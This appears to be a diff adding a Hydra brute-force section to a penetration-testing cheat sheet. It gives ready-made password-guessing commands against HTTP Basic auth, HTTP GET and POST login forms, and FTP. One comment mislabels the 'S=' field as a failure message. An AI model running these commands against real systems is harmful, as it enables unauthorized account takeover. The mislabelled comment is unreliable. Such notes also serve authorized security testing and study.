@@ -1160,6 +1160,44 @@ uniscan -u [URL] -d (Can get emails accounts)
 `nmap -p80 --script http-waf-detect [target website]`
 
 
+**Brute force with Hydra**
+
+https://github.com/gnebbia/hydra_notes
+
+The Hydra parameter "-d" might help you when debugging, it prints the packet contents.
+
+HTTP Basic Authentication
+
+`hydra -L users.txt -P words.txt www.site.com http-head /private/`
+
+HTTP Forms
+
+`hydra -L <users_file> -P <password_file> <url> http[s]-[post|get]-form \`
+`"index.php:param1=value1&param2=value2&user=^USER^&pwd=^PASS^&paramn=valn:[F|S]=messageshowed"`
+
+hydra -l admin -P pass.txt https://url.com https-post-form "index.php:param1=value123&user=^USER^&pass=^PASS^:S=Success!!"
+ # in this example we are in an https post form situation, 
+ # as we may notice as request line we have the following structure
+ # page:parameters:S=message_to_show_in_case_of_failure
+
+
+HTTP Get Login Forms
+
+`hydra -l admin -P /root/Desktop/wordlists/test.txt http://www.website.com \`
+`http-get-form "/brute/index.php:username=^USER^&password=^PASS^&Login=Login:Username and/or password incorrect."`
+
+
+HTTP Post Forms
+
+`hydra 192.168.1.69 http-post-form "/w3af/bruteforce/form_login/dataReceptor.php:user=^USER^&pass=^PASS^:Bad login" \`
+`-L users.txt -P pass.txt -t 10 -w 30 -o hydra-http-post-attack.txt`
+
+FTP
+
+`hydra -L Usernames.txt -P Passwords.txt ftp://[IP]`
+
+
+
 
 
 
